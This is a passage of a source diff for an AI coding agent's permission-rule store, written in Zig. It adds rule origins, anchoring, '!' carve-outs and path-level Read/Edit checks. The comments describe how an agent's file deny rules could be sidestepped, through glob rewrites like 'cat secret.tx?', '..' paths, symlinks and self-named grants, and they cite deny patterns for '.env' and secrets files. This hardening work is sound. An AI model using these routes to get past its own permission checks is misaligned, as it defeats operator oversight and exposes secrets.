@@ -10,6 +10,7 @@ const permission_rule_string = @import("permission_rule_string.zig");
 const tool_name_map = @import("tool_name_map.zig");
 const ssrf_guard = @import("ssrf_guard.zig");
 const bash_ast = @import("bash_ast.zig");
+const bash_read_only = @import("bash_read_only.zig");
 const command_prefix = @import("command_prefix.zig");
 const restricted_mode = @import("restricted_mode.zig");
 // The permission gate matches a rule against the SERIALIZED tool args, which
@@ -43,6 +44,54 @@ pub const Action = enum {
             .ask => "ask",
         };
     }
+};
+
+/// Which half of the file rules a path is checked against in
+/// `Store.decideFileAccess`: `Read(...)` or `Edit(...)`.
+pub const FileAccess = enum { read, write };
+
+/// Where a SINGLE leading slash in a file-pattern rule resolves.
+///
+/// Documented (permissions, "Where a pattern anchors"): "A `/path` pattern
+/// anchors at a directory associated with the settings source that defines
+/// it, so the same rule matches different locations depending on where you
+/// put it", with its own warning that this is NOT the filesystem root ("A
+/// pattern like `/Users/alice/file` isn't an absolute path. The single
+/// leading slash anchors at the settings source, not the filesystem root.
+/// Use `//Users/alice/file` for absolute paths.").
+///
+/// The documented table has three distinct answers, and this enum is one
+/// variant per answer:
+///
+/// | Rule defined in                       | `/path` resolves to              |
+/// | ------------------------------------- | -------------------------------- |
+/// | Project settings `.claude/settings.json`   | `<primary working directory>/path` |
+/// | Local settings `.claude/settings.local.json` | `<primary working directory>/path` |
+/// | User settings `~/.claude/settings.json`    | `~/.claude/path`                 |
+/// | A file passed with `--settings <file>`     | `<directory of file>/path`       |
+/// | CLI flags or session rules                 | `<primary working directory>/path` |
+///
+/// Note the trap the project row carries, spelled out in the docs' own
+/// example: `Edit(/docs/**)` means "edits in `<primary working
+/// directory>/docs/`, **not** `/docs/` or `<primary working
+/// directory>/.claude/docs/`" -- so the project and local rows are NOT the
+/// directory holding their settings file, while the user and `--settings`
+/// rows are exactly that.
+pub const PatternAnchor = enum {
+    /// The session's primary working directory: project settings, local
+    /// settings, CLI flags, session rules, and every rule that did not come
+    /// from a settings file at all (a `rules.tsv` row, `/permissions add`).
+    working_directory,
+    /// The directory holding the settings file the rule came from, read off
+    /// `Rule.source_path`: user settings (`{zcode_home}`), managed policy,
+    /// and a file passed with `--settings`.
+    settings_directory,
+    /// The filesystem root: the stored content is already an absolute path
+    /// this store resolved itself, which only `~`/`~/` expansion produces
+    /// (`expandRuleTilde`). Without this variant a `Read(~/.zshrc)` rule --
+    /// stored expanded as `/Users/alice/.zshrc` -- would be re-anchored at
+    /// its settings source and match nothing.
+    filesystem_root,
 };
 
 pub const ScopeSpec = union(enum) {
@@ -172,6 +221,70 @@ pub fn toolListNamesTool(csv: []const u8, tool_name: []const u8) bool {
     return false;
 }
 
+/// Which surface wrote a rule, for the one decision that depends on it.
+///
+/// `Tool`, `Tool(content)` and `mcp__server__tool` are one grammar written in
+/// several places, and they must MATCH identically wherever they are written
+/// -- that is why they all go through `permission_rule_string.parse`. But the
+/// documented power the BARE spelling has ("To pre-approve paths outside
+/// [the working directories] too, write the bare name of each tool you want")
+/// is documented for a settings `permissions.allow` entry, and granting it to
+/// every surface that shares the grammar would widen configurations nobody
+/// rewrote:
+///
+///   * `.settings_file` -- a `permissions.*` array in a settings source
+///     (user, project, local, policy, `--settings`). The operator's own
+///     standing decision, and the only origin that widens.
+///   * `.cli_flag` -- `--allowedTools` / `--disallowedTools`. The docs
+///     describe these as pre-approving tools for the run; nothing says they
+///     move the filesystem boundary, and for a headless `zcode -p
+///     --allowedTools Write,Edit` workspace containment is the only guard
+///     left. Fails closed: pre-approval only.
+///   * `.per_turn_frontmatter` -- a slash command's or skill's
+///     `allowed-tools:` header. A per-turn grant from a file the model's own
+///     context can name, so it is both ephemeral and non-widening.
+///   * `.session_update` -- a `PermissionRequest` hook's `updatedPermissions`
+///     `addRules` entry with `destination: "session"`, documented as
+///     "in-memory only, discarded when the session ends". Like
+///     `.per_turn_frontmatter` it must never reach `rules.tsv`, but it
+///     outlives the turn that created it, so it is NOT turn-scoped (see
+///     `RuleFlags.turn_scoped`). Non-widening: a hook that wants to move the
+///     filesystem boundary has `addDirectories` for that.
+///
+/// Adding an origin is the place to think about this again; defaulting a new
+/// surface to `.cli_flag` is the safe choice.
+pub const RuleOrigin = enum {
+    settings_file,
+    cli_flag,
+    per_turn_frontmatter,
+    session_update,
+};
+
+/// Is a rule from this origin barred from `rules.tsv`?
+fn originIsEphemeral(origin: RuleOrigin) bool {
+    return switch (origin) {
+        .settings_file, .cli_flag => false,
+        .per_turn_frontmatter, .session_update => true,
+    };
+}
+
+/// Is a rule from this origin revoked when its TURN ends?
+fn originIsTurnScoped(origin: RuleOrigin) bool {
+    return origin == .per_turn_frontmatter;
+}
+
+/// The bits of a rule that are not part of matching, named rather than passed
+/// as a run of trailing bools.
+const RuleFlags = struct {
+    ephemeral: bool = false,
+    turn_scoped: bool = false,
+    widens_outside_workspace: bool = false,
+    /// Where a single leading slash in this rule's file pattern anchors. The
+    /// default is the documented answer for every source that is not a user,
+    /// policy or `--settings` file. See `PatternAnchor`.
+    pattern_anchor: PatternAnchor = .working_directory,
+};
+
 pub const Rule = struct {
     action: Action,
     scope: Scope,
@@ -195,6 +308,71 @@ pub const Rule = struct {
     /// process. `stripDangerous`'s comment makes the same point about why its
     /// own in-memory edits are not saved.
     ephemeral: bool = false,
+    /// True for an ephemeral rule whose life is ONE TURN, not the session:
+    /// a slash command's or skill's `allowed-tools:` grant, which
+    /// `revokeTurnAllowedTools` takes back when that turn ends.
+    ///
+    /// `ephemeralCount` / `truncateEphemeral` -- the grant/revoke pair -- work
+    /// on exactly these rules. The distinction exists because a
+    /// `PermissionRequest` hook's `addRules` entry with `destination:
+    /// "session"` is equally in-memory-only but is documented to last until
+    /// "the session ends": counted among the turn-scoped rules it would have
+    /// been revoked by the next `revokeTurnAllowedTools` of an unrelated
+    /// slash command, silently taking back a grant the hook made for the
+    /// rest of the run.
+    ///
+    /// Always false for a durable rule; only meaningful alongside `ephemeral`.
+    turn_scoped: bool = false,
+    /// True when this rule carries the one documented power the BARE tool
+    /// spelling has and the parenthesised one does not: pre-approving a file
+    /// tool OUTSIDE the working directories. Two things must hold --
+    ///
+    ///   * it was written as the bare tool name (`Write`, not `Write(*)` and
+    ///     not `Write(docs/**)`), which only `permission_rule_string.parse`
+    ///     can see, because the grammar collapses an empty and a `*` content
+    ///     to the same tool-wide rule for MATCHING; and
+    ///   * it came from a settings file's `permissions.*` array, not from
+    ///     `--allowedTools` or an `allowed-tools:` header. See `RuleOrigin`.
+    ///
+    /// Matching ignores it entirely. False for a rule that did not come
+    /// through the rule-string grammar at all (a `rules.tsv` row,
+    /// `/permissions add <tool> <content>`), since those carry a tool/content
+    /// pair with no spelling to read -- which fails closed: no widening.
+    ///
+    /// Read only by `Store.widensToolOutsideWorkspace`.
+    widens_outside_workspace: bool = false,
+    /// True when this entry is a gitignore `!` NEGATION rather than a rule of
+    /// its own: a file-pattern tool whose content starts with `!`.
+    ///
+    /// Documented (permissions, "Special characters and `!` negation"): "A
+    /// deny or ask pattern that starts with `!` is a gitignore negation. It
+    /// carves the paths it matches out of the `path` or `./path` rules listed
+    /// before it." So such an entry decides NOTHING on its own -- every
+    /// matcher skips it -- and instead removes paths from the entries above
+    /// it, which is `Store.negationCarvesOut`.
+    ///
+    /// `args_contains` keeps the `!`, so `/permissions` shows the operator
+    /// the line that is really in their settings file and `saveToFile`
+    /// round-trips it. The pattern to match is `args_contains[1..]`, read
+    /// through `negationPattern`.
+    ///
+    /// Set at `addRuleFlagged` -- the one place every rule enters the store --
+    /// so a settings.json entry, a `rules.tsv` row and `/permissions add` all
+    /// agree on what a leading `!` means. Only for a file-pattern tool: a
+    /// `Bash(!foo)` rule has no path to carve out of anything, so its `!`
+    /// stays the literal character the command text would have to contain.
+    negated: bool = false,
+    /// Where a SINGLE leading slash in `args_contains` resolves, for a
+    /// file-pattern tool. See `PatternAnchor` for the documented table and
+    /// `ruleAnchorDir` for the directory each variant names.
+    ///
+    /// This is a property of the rule's SETTINGS SOURCE, not of the pattern:
+    /// the identical line `Read(/secrets/**)` blocks `{zcode_home}/secrets/**`
+    /// in user settings and `<primary working directory>/secrets/**` in
+    /// project settings. Defaults to the working directory, which is both the
+    /// documented answer for the sources that are not a settings file and the
+    /// fail-closed one: it never reaches outside the session's own tree.
+    pattern_anchor: PatternAnchor = .working_directory,
 
     pub fn deinit(self: *Rule, allocator: std.mem.Allocator) void {
         self.scope.deinit(allocator);
@@ -380,6 +558,21 @@ pub const Store = struct {
             .policy, .flag, .user => .global,
         };
 
+        // Where a `/path` pattern from THIS source anchors. Documented
+        // (permissions, "Where a pattern anchors"): the project and local
+        // rows resolve at "`<primary working directory>/path`" -- explicitly
+        // not at the `.claude` directory the file sits in ("`Edit(/docs/**)`:
+        // edits in `<primary working directory>/docs/`, not `/docs/` or
+        // `<primary working directory>/.claude/docs/`") -- while user
+        // settings resolve at "`~/.claude/path`" and a `--settings` file at
+        // "`<directory of file>/path`", both of which are the directory
+        // holding the file. Managed policy has no row of its own; it is a
+        // settings file like the other two, so it reads the same way.
+        const anchor: PatternAnchor = switch (source) {
+            .project, .local => .working_directory,
+            .user, .policy, .flag => .settings_directory,
+        };
+
         const arrays = [_]struct { key: []const u8, action: Action }{
             .{ .key = "allow", .action = .allow },
             .{ .key = "deny", .action = .deny },
@@ -393,7 +586,7 @@ pub const Store = struct {
                     // Tolerate malformed (non-string) entries: skip, do not fail.
                     else => continue,
                 };
-                self.addSettingsRule(entry.action, scope, rule_str, path, label, false) catch continue;
+                self.addSettingsRule(entry.action, scope, rule_str, path, label, .settings_file, anchor) catch continue;
             }
         }
     }
@@ -409,16 +602,64 @@ pub const Store = struct {
         rule_str: []const u8,
         source_path: []const u8,
         source_label: []const u8,
-        ephemeral: bool,
+        origin: RuleOrigin,
+        anchor: PatternAnchor,
     ) !void {
         const trimmed = std.mem.trim(u8, rule_str, " \t\r\n");
         if (trimmed.len == 0) return error.InvalidPermissionRule;
 
         // MCP rule: keep the whole name as the tool, no args split. An MCP
         // tool id has no `Tool(content)` shape, so it bypasses the grammar.
+        //
+        // ONE exception, and the docs draw the line in exactly this place:
+        // "To match a parameter on an MCP tool, pass a deny rule with
+        // `--disallowedTools`. When Claude Code loads a settings file, it
+        // skips any `mcp__` rule that has parentheses." (permissions,
+        // "Tool-specific permission rules".) The flag is therefore the only
+        // route the parameter form has, and the skip is a property of the
+        // SETTINGS FILE, not of the grammar -- so the `mcp__` bypass is
+        // conditioned on provenance.
+        //
+        // Unconditional, it made the flag inert rather than unsupported:
+        // `--disallowedTools "mcp__bench__echo(text:SECRET)"` was stored as a
+        // tool literally named `mcp__bench__echo(text:SECRET)`, a name no
+        // invoked tool can ever equal, so an operator's deny rule matched
+        // nothing and said nothing. Routing it through the grammar needs no
+        // new matcher: `contentMatches` asks `paramRuleMatches` before any
+        // per-tool specifier branch, and that form only wants a colon, an
+        // identifier and a value -- it is already tool-agnostic.
+        //
+        // Fail-closed in both directions. It can only make a DENY rule match
+        // more (`paramRuleMatches` returns false for `.allow` outright), and
+        // a rule whose content is not the parameter form keeps the
+        // whole-name behaviour below, so nothing that used to be stored as a
+        // literal name silently becomes a narrower rule.
         if (std.mem.startsWith(u8, trimmed, "mcp__")) {
+            if (origin == .cli_flag) {
+                if (try mcpParamRule(self.allocator, trimmed)) |parsed_param| {
+                    var value = parsed_param;
+                    defer value.deinit(self.allocator);
+                    const content = value.rule_content.?;
+                    noteDeadRule(action, value.tool_name, content, trimmed, source_label);
+                    try self.addRuleFlagged(
+                        action,
+                        scope,
+                        value.tool_name,
+                        content,
+                        source_path,
+                        0,
+                        source_label,
+                        .{ .pattern_anchor = anchor },
+                    );
+                    return;
+                }
+            }
             noteDeadRule(action, trimmed, "", trimmed, source_label);
-            try self.addRuleFlagged(action, scope, trimmed, "", source_path, 0, source_label, ephemeral);
+            try self.addRuleFlagged(action, scope, trimmed, "", source_path, 0, source_label, .{
+                .ephemeral = originIsEphemeral(origin),
+                .turn_scoped = originIsTurnScoped(origin),
+                .pattern_anchor = anchor,
+            });
             return;
         }
 
@@ -440,7 +681,16 @@ pub const Store = struct {
             source_path,
             0,
             source_label,
-            ephemeral,
+            .{
+                .ephemeral = originIsEphemeral(origin),
+                .turn_scoped = originIsTurnScoped(origin),
+                // The documented outside-the-working-directories grant is a
+                // property of a settings `permissions.allow` ENTRY, not of
+                // the rule-string grammar that several surfaces share. See
+                // `RuleOrigin`.
+                .widens_outside_workspace = value.bare_name and origin == .settings_file,
+                .pattern_anchor = anchor,
+            },
         );
     }
 
@@ -453,6 +703,10 @@ pub const Store = struct {
     /// exactly the same spelling (`Bash(touch:*)`), and a grant from there has
     /// to be parsed by the same grammar or it means something different from
     /// the identical line in a settings file.
+    ///
+    /// This is the `.cli_flag` origin: it pre-approves the call and nothing
+    /// more. A grant that is also meant to reach outside the working
+    /// directories goes through `addSettingsFileRuleString`.
     pub fn addRuleString(
         self: *Store,
         action: Action,
@@ -461,7 +715,46 @@ pub const Store = struct {
         source_path: []const u8,
         source_label: []const u8,
     ) !void {
-        return self.addSettingsRule(action, scope, rule_str, source_path, source_label, false);
+        return self.addSettingsRule(action, scope, rule_str, source_path, source_label, .cli_flag, .working_directory);
+    }
+
+    /// `addRuleString` for an entry that really came out of a settings file's
+    /// `permissions.allow`/`deny`/`ask` array -- the one surface where the
+    /// bare tool spelling carries the documented
+    /// outside-the-working-directories grant (`widensToolOutsideWorkspace`).
+    ///
+    /// `loadSourceRules` is the production caller; it is public so a test can
+    /// build the same rule without a settings file on disk.
+    ///
+    /// Anchors a `/path` pattern at the primary working directory, which is
+    /// the documented answer for the project and local rows of
+    /// `PatternAnchor`'s table. A user, policy or `--settings` source anchors
+    /// elsewhere and goes through `addSettingsFileRuleStringAnchored`.
+    pub fn addSettingsFileRuleString(
+        self: *Store,
+        action: Action,
+        scope: ScopeSpec,
+        rule_str: []const u8,
+        source_path: []const u8,
+        source_label: []const u8,
+    ) !void {
+        return self.addSettingsFileRuleStringAnchored(action, scope, rule_str, source_path, source_label, .working_directory);
+    }
+
+    /// `addSettingsFileRuleString` for a source whose `/path` patterns do NOT
+    /// anchor at the primary working directory: user settings and managed
+    /// policy anchor at their settings directory, and so does a file passed
+    /// with `--settings`. See `PatternAnchor`.
+    pub fn addSettingsFileRuleStringAnchored(
+        self: *Store,
+        action: Action,
+        scope: ScopeSpec,
+        rule_str: []const u8,
+        source_path: []const u8,
+        source_label: []const u8,
+        anchor: PatternAnchor,
+    ) !void {
+        return self.addSettingsRule(action, scope, rule_str, source_path, source_label, .settings_file, anchor);
     }
 
     /// `addRuleString` for a grant that must not outlive this process: the rule
@@ -477,29 +770,57 @@ pub const Store = struct {
         source_path: []const u8,
         source_label: []const u8,
     ) !void {
-        return self.addSettingsRule(action, scope, rule_str, source_path, source_label, true);
+        return self.addSettingsRule(action, scope, rule_str, source_path, source_label, .per_turn_frontmatter, .working_directory);
     }
 
-    /// How many ephemeral rules the store currently holds. Taken as a mark
-    /// before a scoped grant and handed back to `truncateEphemeral` to undo
-    /// exactly the rules added since -- counting rather than indexing, so a
-    /// durable rule added in between (an interactive "always allow") does not
-    /// shift what gets revoked.
+    /// `addRuleString` for a `PermissionRequest` hook's `updatedPermissions`
+    /// `addRules` entry with `destination: "session"` -- "in-memory only,
+    /// discarded when the session ends".
+    ///
+    /// In-memory only, so `saveToFile` skips it exactly as it skips a per-turn
+    /// grant: a hook's answer to one permission request has no business being
+    /// written to `{zcode_home}/permissions/rules.tsv` by the next unrelated
+    /// `/permissions add` and reloaded by every future session.
+    ///
+    /// But NOT turn-scoped, which is the whole point of the entry: the thing
+    /// it exists to do is pre-approve a FOLLOWING call, for the rest of the
+    /// run. See `Rule.turn_scoped`.
+    pub fn addSessionRuleString(
+        self: *Store,
+        action: Action,
+        scope: ScopeSpec,
+        rule_str: []const u8,
+        source_path: []const u8,
+        source_label: []const u8,
+    ) !void {
+        return self.addSettingsRule(action, scope, rule_str, source_path, source_label, .session_update, .working_directory);
+    }
+
+    /// How many TURN-SCOPED ephemeral rules the store currently holds. Taken
+    /// as a mark before a scoped grant and handed back to `truncateEphemeral`
+    /// to undo exactly the rules added since -- counting rather than indexing,
+    /// so a durable rule added in between (an interactive "always allow") does
+    /// not shift what gets revoked.
+    ///
+    /// Session-scoped in-memory rules (`addSessionRuleString`) are
+    /// deliberately not counted and not revoked: they are ephemeral in the
+    /// "never written to disk" sense only.
     pub fn ephemeralCount(self: *const Store) usize {
         var n: usize = 0;
         for (self.rules.items) |*rule| {
-            if (rule.ephemeral) n += 1;
+            if (rule.ephemeral and rule.turn_scoped) n += 1;
         }
         return n;
     }
 
-    /// Drop every ephemeral rule past the first `keep`, in store order.
-    /// `truncateEphemeral(0)` drops them all. Durable rules are untouched.
+    /// Drop every turn-scoped ephemeral rule past the first `keep`, in store
+    /// order. `truncateEphemeral(0)` drops them all. Durable rules and
+    /// session-scoped in-memory rules are untouched.
     pub fn truncateEphemeral(self: *Store, keep: usize) void {
         var seen: usize = 0;
         var index: usize = 0;
         while (index < self.rules.items.len) {
-            if (!self.rules.items[index].ephemeral) {
+            if (!(self.rules.items[index].ephemeral and self.rules.items[index].turn_scoped)) {
                 index += 1;
                 continue;
             }
@@ -554,7 +875,11 @@ pub const Store = struct {
                 // tolerance `loadSourceRules` gives a malformed settings.json
                 // entry. The flag parser in cli/args.zig has already reported
                 // anything it can detect syntactically.
-                self.addSettingsRule(list.action, .global, entry, "", list.label, false) catch continue;
+                // `.cli_flag`: these flags pre-approve the call, they do not
+                // move the filesystem boundary. See `RuleOrigin`.
+                // `.working_directory`: documented as the anchor for "CLI
+                // flags or session rules" (`PatternAnchor`).
+                self.addSettingsRule(list.action, .global, entry, "", list.label, .cli_flag, .working_directory) catch continue;
             }
         }
     }
@@ -582,14 +907,206 @@ pub const Store = struct {
     /// against it. Deny rules only -- an `ask` rule has nobody to ask on this
     /// path, and an `allow` rule is not a reason to inject anything.
     pub fn readDeniesPath(self: *const Store, cwd: []const u8, path: []const u8) bool {
+        const decided = self.decideFileAccess(cwd, .read, path) orelse return false;
+        return decided.action == .deny;
+    }
+
+    /// The file rules' verdict on ONE path, named directly instead of mined
+    /// out of a tool call's arguments.
+    ///
+    /// `decide` answers "may this CALL run", which needs a tool name and an
+    /// args blob. Two surfaces have a path and no call: the prompt-context
+    /// assembler, which injects a file's bytes with no tool call at all
+    /// (`readDeniesPath`), and a Bash command's file operands -- a redirect
+    /// target, a `tee` destination, the argument of a recognised file command
+    /// (`core/bash_file_access.zig`). Documented (permissions, "What `Read`
+    /// and `Edit` rules cover"): "In a Bash command Claude Code can analyze,
+    /// they also apply to redirection targets and file commands it
+    /// recognizes", and "Redirections" splits the two halves -- an output
+    /// redirect or a `tee` target is checked against "your `Edit` allow and
+    /// deny rules", an input redirect against "your `Read` allow and deny
+    /// rules". That split is the `access` argument.
+    ///
+    /// Everything else is the same machinery `decide` uses, deliberately:
+    /// the same deny-then-ask-then-allow class precedence, the same
+    /// `ruleToolCovers` families (so a `Read` deny still blocks a write, and
+    /// an `Edit` rule still reaches `Write`), the same gitignore path
+    /// matching and the same `!` carve-out. A second copy of any of those
+    /// would be a second thing to drift.
+    ///
+    /// `path` may be relative: it is resolved against `cwd` and through
+    /// symlinks exactly as `pathContentMatches` resolves a tool's path
+    /// argument, so a `..` or a planted symlink cannot walk around a rule.
+    pub fn decideFileAccess(
+        self: *const Store,
+        cwd: []const u8,
+        access: FileAccess,
+        path: []const u8,
+    ) ?DecideResult {
+        const tool: []const u8 = switch (access) {
+            .read => "Read",
+            .write => "Edit",
+        };
+        var abs_buf: [std.fs.max_path_bytes]u8 = undefined;
+        var real_buf: [std.fs.max_path_bytes]u8 = undefined;
+        var anchor_buf: [std.fs.max_path_bytes]u8 = undefined;
+        const abs = resolveLexical(&abs_buf, cwd, path);
+        const canonical = if (abs) |a| canonicalizePath(&real_buf, a) else null;
+        const effective = canonical orelse abs;
+
+        const order = [_]Action{ .deny, .ask, .allow };
+        for (order) |want| {
+            for (self.rules.items, 0..) |*rule, index| {
+                if (rule.action != want) continue;
+                if (rule.negated) continue;
+                if (!scopeMatches(rule.scope, cwd)) continue;
+                if (!ruleToolCovers(rule, tool, .{})) continue;
+                // A tool-wide rule (a bare `Read`, or a `*` content) covers
+                // every path this tool could touch.
+                if (rule.args_contains.len > 0 and
+                    !std.mem.eql(u8, rule.args_contains, "*") and
+                    !rulePatternCoversPath(rule.args_contains, want, cwd, ruleAnchorDir(rule, cwd, &anchor_buf), effective, abs, path)) continue;
+                if (rule.args_contains.len > 0) {
+                    if (effective orelse abs) |resolved| {
+                        if (self.negationCarvesOut(cwd, tool, index, resolved)) continue;
+                    }
+                }
+                return .{ .action = want, .match = .{ .index = index, .rule = rule } };
+            }
+        }
+        return null;
+    }
+
+    /// Could ANY rule in the store refuse or question an `access` of some
+    /// path? A path-free question, so a caller that has an operand whose path
+    /// the shell only resolves at run time can still tell the two situations
+    /// apart.
+    ///
+    /// `core/bash_file_access.zig` reports such an operand with no path at
+    /// all -- `cat *.env`, `cat secret.tx?`, `cat $f`. The docs say a READ
+    /// command's own glob does not prompt: "Commands such as `ls *.ts` and
+    /// `head src/*.py` run without a prompt despite the unquoted glob." But
+    /// that is a statement about prompting, not about skipping the rules: if
+    /// a `Read` deny rule is in force, a one-character rewrite
+    /// (`cat secret.txt` -> `cat secret.tx?`) must not be a way around it.
+    /// This is the predicate that separates them -- with no non-allow
+    /// `Read`-family rule in the store there is nothing the unresolved path
+    /// could run into, so the documented examples still run silently.
+    ///
+    /// `deny` and `ask` only: an `allow` rule is not a reason to escalate,
+    /// and a rule out of scope for `cwd` cannot apply. Tool-wide rules (a
+    /// bare `Read`, a `Read(*)`) count, since they cover every path.
+    pub fn anyFileRuleCouldMatch(self: *const Store, cwd: []const u8, access: FileAccess) bool {
+        const tool: []const u8 = switch (access) {
+            .read => "Read",
+            .write => "Edit",
+        };
         for (self.rules.items) |*rule| {
-            if (rule.action != .deny) continue;
+            if (rule.action == .allow) continue;
+            if (rule.negated) continue;
             if (!scopeMatches(rule.scope, cwd)) continue;
-            if (!(std.mem.eql(u8, rule.tool, "Read") or std.mem.eql(u8, rule.tool, "*"))) continue;
-            // A bare `Read` (or `*`) deny rule denies reading anything.
-            if (rule.args_contains.len == 0) return true;
-            if (std.mem.eql(u8, rule.args_contains, "*")) return true;
-            if (pathPatternMatches(rule.args_contains, cwd, path)) return true;
+            if (!ruleToolCovers(rule, tool, .{})) continue;
+            return true;
+        }
+        return false;
+    }
+
+    /// Does any entry in the store carry a `!` negation? A cheap guard so the
+    /// carve-out scan -- and the path resolution `decideForm` needs to run
+    /// it -- costs nothing in the overwhelmingly common case of a rule set
+    /// with no negation in it.
+    fn anyNegation(self: *const Store) bool {
+        for (self.rules.items) |*rule| {
+            if (rule.negated) return true;
+        }
+        return false;
+    }
+
+    /// Does a `!` negation carve `path` out of the rule at `matched_index`?
+    ///
+    /// Documented (permissions, "Special characters and `!` negation"): "A
+    /// deny or ask pattern that starts with `!` is a gitignore negation. It
+    /// carves the paths it matches out of the `path` or `./path` rules listed
+    /// before it. In one settings file's `deny` list, `Read(*.env)` followed
+    /// by `Read(!sample.env)` blocks every file whose name ends in `.env` at
+    /// any depth, except files named `sample.env`. A `!` rule listed first
+    /// carves nothing out."
+    ///
+    /// Four conditions, each from that section:
+    ///   * listed AFTER the rule it carves out (`A ! rule listed first
+    ///     carves nothing out`);
+    ///   * from the same settings file ("The carve-out reaches only rules
+    ///     from the same source. A `Read(!.env)` in project settings [...]
+    ///     doesn't cancel a `Read(./.env)` deny from managed settings");
+    ///   * the carved rule is a `path` / `./path` pattern, not one anchored
+    ///     with `/`, `~/` or `//` (`patternIsCwdRelativeForm`);
+    ///   * no rule blocks a DIRECTORY above `path` as a whole ("A carve-out
+    ///     can't reopen a file inside a directory that a rule blocks as a
+    ///     whole. With `Read(secrets/**)` and `Read(!secrets/public/**)`,
+    ///     Claude Code still blocks `secrets/public` along with the rest of
+    ///     `secrets`") -- which is gitignore's own rule that a file cannot be
+    ///     re-included once a parent directory is excluded.
+    ///
+    /// Same action only: a negation in the `deny` list says nothing about the
+    /// `ask` list, and narrowing an `allow` list the same way is the
+    /// fail-closed direction.
+    fn negationCarvesOut(
+        self: *const Store,
+        cwd: []const u8,
+        tool: []const u8,
+        matched_index: usize,
+        path: []const u8,
+    ) bool {
+        const matched = &self.rules.items[matched_index];
+        if (!patternIsCwdRelativeForm(matched.args_contains)) return false;
+
+        var carved = false;
+        for (self.rules.items[matched_index + 1 ..]) |*negation| {
+            if (!negation.negated) continue;
+            if (negation.action != matched.action) continue;
+            if (!std.mem.eql(u8, negation.source_path, matched.source_path)) continue;
+            if (!std.mem.eql(u8, negation.source_label, matched.source_label)) continue;
+            if (!scopeMatches(negation.scope, cwd)) continue;
+            if (!std.mem.eql(u8, negation.tool, matched.tool)) continue;
+            const pattern = negationPattern(negation.args_contains);
+            if (pattern.len == 0) continue;
+            // `negationPattern` has already stripped any `/`, `~/` or `//`
+            // anchor off the entry: "Claude Code reads a `!` pattern relative
+            // to the current directory even when `/`, `~/`, or `//` follows
+            // the `!`". So the pattern that reaches here is cwd-relative by
+            // construction and `cwd` is its anchor too.
+            if (!pathPatternMatches(pattern, cwd, cwd, path)) continue;
+            carved = true;
+            break;
+        }
+        if (!carved) return false;
+        return !self.ancestorDirectoryMatched(cwd, tool, matched, path);
+    }
+
+    /// Does a non-negated rule from the same source match a DIRECTORY above
+    /// `path`? See `negationCarvesOut` for why a carve-out stops there.
+    fn ancestorDirectoryMatched(
+        self: *const Store,
+        cwd: []const u8,
+        tool: []const u8,
+        matched: *const Rule,
+        path: []const u8,
+    ) bool {
+        var anchor_buf: [std.fs.max_path_bytes]u8 = undefined;
+        var dir = std.fs.path.dirname(path);
+        while (dir) |ancestor| : (dir = std.fs.path.dirname(ancestor)) {
+            if (ancestor.len == 0) break;
+            for (self.rules.items) |*rule| {
+                if (rule.negated) continue;
+                if (rule.action != matched.action) continue;
+                if (rule.args_contains.len == 0) continue;
+                if (!std.mem.eql(u8, rule.source_path, matched.source_path)) continue;
+                if (!std.mem.eql(u8, rule.source_label, matched.source_label)) continue;
+                if (!scopeMatches(rule.scope, cwd)) continue;
+                if (!ruleToolCovers(rule, tool, .{})) continue;
+                if (pathPatternMatches(rule.args_contains, cwd, ruleAnchorDir(rule, cwd, &anchor_buf), ancestor)) return true;
+            }
+            if (ancestor.len == 1 and isPathSep(ancestor[0])) break;
         }
         return false;
     }
@@ -630,7 +1147,7 @@ pub const Store = struct {
         source_line: usize,
         source_label: []const u8,
     ) !void {
-        return self.addRuleFlagged(action, scope, tool, args_contains, source_path, source_line, source_label, false);
+        return self.addRuleFlagged(action, scope, tool, args_contains, source_path, source_line, source_label, .{});
     }
 
     fn addRuleFlagged(
@@ -642,7 +1159,7 @@ pub const Store = struct {
         source_path: []const u8,
         source_line: usize,
         source_label: []const u8,
-        ephemeral: bool,
+        flags: RuleFlags,
     ) !void {
         try validateField("tool", tool, false);
         try validateField("args_contains", args_contains, true);
@@ -685,10 +1202,53 @@ pub const Store = struct {
             .source_path = try self.allocator.dupe(u8, source_path),
             .source_line = source_line,
             .source_label = try self.allocator.dupe(u8, source_label),
-            .ephemeral = ephemeral,
+            .ephemeral = flags.ephemeral,
+            .turn_scoped = flags.turn_scoped,
+            .widens_outside_workspace = flags.widens_outside_workspace,
+            .negated = isNegationContent(canonical_tool, args_contains),
+            // A `~`/`~/` content was just resolved to a real absolute path,
+            // so its leading slash is a FILESYSTEM root and not the settings
+            // source the caller's flag names. Without this the expansion
+            // above would defeat itself: `Read(~/.zshrc)` in user settings
+            // would be re-read as `{zcode_home}/Users/alice/.zshrc`.
+            .pattern_anchor = if (expandRuleTildeApplies(canonical_tool, args_contains))
+                .filesystem_root
+            else
+                flags.pattern_anchor,
         };
         errdefer rule.deinit(self.allocator);
+        if (rule.negated) self.noteDeadNegation(&rule, source_label);
+        // Here rather than in `noteDeadRule`, because this is THE funnel every
+        // rule enters the store through: a settings.json entry, a CLI flag, a
+        // `rules.tsv` row and `/permissions add` all land on it, and only the
+        // first of those goes through the rule-string path `noteDeadRule`
+        // hangs off.
+        if (pathScopedRuleIsInert(&rule)) warnInertPathRule(&rule);
         try self.rules.append(rule);
+    }
+
+    /// Log a `!` negation that has nothing above it to carve out of, the way
+    /// `noteDeadRule` logs the other entries the grammar stores but the gate
+    /// cannot honour. The two documented ways to write one that does nothing
+    /// are listing it FIRST ("A `!` rule listed first carves nothing out")
+    /// and pointing it at an anchored rule in another settings file ("The
+    /// carve-out reaches only rules from the same source"). Either way the
+    /// operator wrote an exception that is not in force, and the only
+    /// evidence without this line is a file that stays blocked.
+    fn noteDeadNegation(self: *const Store, negation: *const Rule, source_label: []const u8) void {
+        for (self.rules.items) |*rule| {
+            if (rule.negated) continue;
+            if (rule.action != negation.action) continue;
+            if (!std.mem.eql(u8, rule.tool, negation.tool)) continue;
+            if (!std.mem.eql(u8, rule.source_path, negation.source_path)) continue;
+            if (!std.mem.eql(u8, rule.source_label, negation.source_label)) continue;
+            if (!patternIsCwdRelativeForm(rule.args_contains)) continue;
+            return;
+        }
+        std.log.debug(
+            "permission_rules: {s} negation '{s}({s})' ({s}) has no earlier relative-path rule in the same source to carve out of",
+            .{ negation.action.toString(), negation.tool, negation.args_contains, source_label },
+        );
     }
 
     pub fn removeAt(self: *Store, index: usize) !void {
@@ -811,11 +1371,24 @@ pub const Store = struct {
         // Same namespace fold as `decideForm`, or `/permissions explain` would
         // answer "no rule matches" for a call the gate actually denies.
         const call_tool = tool_name_map.canonicalCallName(tool);
+        // Same `!` carve-out as `decideForm`, for the same reason the
